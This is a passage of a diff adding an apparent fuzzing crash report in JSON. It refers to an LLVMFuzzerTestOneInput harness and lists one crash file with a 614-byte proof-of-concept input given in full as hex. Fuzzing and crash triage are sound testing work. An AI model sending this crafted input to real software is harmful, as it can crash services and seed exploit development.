(plus a main() that reads a file into LLVMFuzzerTestOneInput). The exact harness source is embedded in 'harness_source' of this report.",
+   "related_crash_files": [
+    {
+     "file": "scan_y_000.bin",
+     "size": 614,
+     "poc_hex": "05 80 80 80 ff ff ff f9 ff ff ff 80 ff 0e 00 03 03 03 03 03 03 03 03 03 03 03 03 03 03 01 03 02 22 ff ff ff ff ff ff ff 80 80 80 80 ff ff ff f9 ff ff ff ff 00 7f ff 00 00 00 00 00 ff 00 7f ff 00 ff 00 15 00 00 00 ff ff ff ff ff 00 00 00 00 00 00 00 00 00 0d fa 00 00 00 00 00 ff ff ff 80 00 ff ff 00 00 00 00 00 00 00 00 ff 00 00 ff ff ff ff 00 00 ff ff 00 00 00 00 00 00 00 dc dd de df e0 e1 e2 e3 ff 00 00 00 01 00 ff ff 00 00 00 00 ff ff ff ff ff ff ff ff 00 00 ff ff 00 ff ff ff 00 5a 00 00 00 ff ff 64 02 00 00 ff 00 ff ff ff 00 00 ff ff ff ff 00 00 ff ff ec fe ff ff ff ff ff ff ff ff ff ff ff ff ff ff ff ff ff ff ff ff ff ff ff ff ff ff ff ff ff ff ff ff ff ff ff ff ff 41 41 41 4a 4b 4c ff ff ff ff ff 00 00 ff ff 33 00 00 0d ff ff ff ff 00 00 ff ff 00 00 00 00 00 00 ff ff 00 00 ff 7f ff ff ff ff 00 00 00 00 0b 00 00 00 00 00 ff f4 ff ff 00 7f 00 00 ff 00 00 00 00 ff ff ff ff ff 00 00 7f 01 03 10 01 03 03 01 03 01 00 00 ff 00 00 00 00 ff cd 00 ff 7f ff ff ff ff 04 00 00 00 0b 00 00 00 00 00 00 01 dc 00 ff ff 10 00 00 00 00 02 01 01 01 ff ff ff 00 98 00 ff ff 00 08 e4 ff ff 00 00 ff a4 00 ff ff ff ff ff ff 00 00 ff ff 00 04 00 00 00 00 11 00 00 0b 00 00 00 00 02 ff 00 00 00 00 00 ff 00 7f 00 00 ff 00 00 00 00 ff ff ff 00 00 ff 00 00 ff 7f ff ff ff 00 00 00 00 00 00 00 00 00 01 01 00 f3 00 ff ff 00 1f 00 00 ff ff ff ff ff ff ff ff 00 02 01 01 01 ff ff ff 00 98 00 ff ff 00 08 e4 ff ff 00 00 ff a4 00 00 00 00 00 00 ff ff 00 00 ff 7f 03 03 03 03 00 01 ff ff ff ff ff ff ff ff ff ff 80 80 80 80 ff ff ff f9 ff 7f ff ff 1a ff ff ff 00 00 00 00 ff ff ff ff ff 00 20 ff 00 3c 3d 3e 3f 40 41 41 41 41 41 5a 00 00 00 ff ff 64 00 00 00 ff 00 00 ff fc ff ff ff ff 41 41 41 4a 4b 4c 4d 4e 4f 50 51 7f ff ff ff ff 00 b4 b9 00 00 ff ff ff ff ff 00 ff ff 00 00 00 00 00 00 ff ff 00 00 ff ff 00 00 00 00 ff ff f7 00 17 ff 00 00 ff 00 00"
+    }
+   ],
+   "crash_count": 1
+  }
+ ]
+}
